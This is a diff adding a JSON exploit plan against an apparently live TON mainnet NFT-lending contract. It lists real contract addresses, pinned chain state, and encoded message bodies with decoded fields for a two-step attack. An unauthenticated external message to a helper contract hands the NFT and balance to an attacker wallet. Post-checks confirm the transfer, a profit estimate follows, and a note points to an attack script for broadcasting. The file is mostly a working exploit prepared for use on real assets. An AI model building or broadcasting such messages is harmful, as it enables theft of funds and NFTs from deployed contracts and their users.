@@ -1,0 +1,47 @@
+{
+ "chain": "TON mainnet (workchain 0, global_id -239)",
+ "note": "Unsigned illustrative messages from dry-run with zero placeholder attacker address; replace owner/attacker with your wallet address. Prefer broadcast/ton_attack.mjs through run.sh (env keys only). No signatures / no private keys included.",
+ "pinned_live_state": {
+  "masterchain_seqno": 115087679,
+  "state_fetch_seqno_head_end": 115087948,
+  "dryrun_latest_seqno": 115098087
+ },
+ "master": "EQAboKdDr5w2vB-Z2FoRPeunrvycBdwVOK9V4Wy6re07hF1m",
+ "master_code_hash": "xBf368R5dVA0Tp+M0Zerf90k3R1nbz5Oq89w4PwdHf4=",
+ "nft": "EQAmMafImYelUdLSex0wObfMdIMOqpIar2Zt-zEMmHg4boDi",
+ "expected_helper_for_placeholder_attacker": "EQDyPnUAjO-owZ2usddOjnay3gMBI4XhamqXgMLIhAffsrrA",
+ "messages": [
+  {
+   "step": 1,
+   "direction": "attacker wallet -> master (internal)",
+   "to": "EQAboKdDr5w2vB-Z2FoRPeunrvycBdwVOK9V4Wy6re07hF1m",
+   "attached_value_ton": "10.2",
+   "body_boc_base64": "te6cckEBAQEAQgAAfyxQTi0AAAAAAAAAAIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAoEqBfIAI7msoAAAAAAAAAqMBDClUyg",
+   "decoded": {
+    "op": "0x2c504e2d (make_offer)",
+    "query_id": "0",
+    "owner": "<attacker address>",
+    "offer_amount_ton": "10",
+    "apr_amount_ton": "2",
+    "loan_duration_seconds": "86400"
+   },
+   "expected": "master deploys Helper (owner=attacker) and forwards 10 TON offer; excess returned"
+  },
+  {
+   "step": 2,
+   "direction": "external message -> helper (unauthenticated, empty body)",
+   "to": "<expected_helper>",
+   "body_boc_base64": "te6cckEBAQEAJQAARYgB5HzqARnfUYM7XWOunRztZbwGAkcLwtTVLwGFkQgPv2QE05KjjQ==",
+   "decoded": {
+    "body": "empty"
+   },
+   "expected": "helper accept_message(); now()+accepted(0)>loan_duration(86400) true; sends give_away_nft to master (user=helper.owner=attacker); send_destroy(attacker) returns ~10 TON minus reserve; master sends NFT + residual balance to attacker"
+  }
+ ],
+ "post_checks": [
+  "NFT owner == attacker",
+  "attacker balance delta ~ +66,382,364 lamports (+0.066382364 TON) including gas and reserve",
+  "master and helper balances end at ~8,000,000 lamports reserve"
+ ],
+ "expected_economics": "NO-GO economics: on-chain net +0.066382364 TON (~$0.045); round-trip ETH<->TON fixed costs ~$0.66 -> ETH-treasury net ~-$0.62; NFT domain has no observable bid/listing."
+}
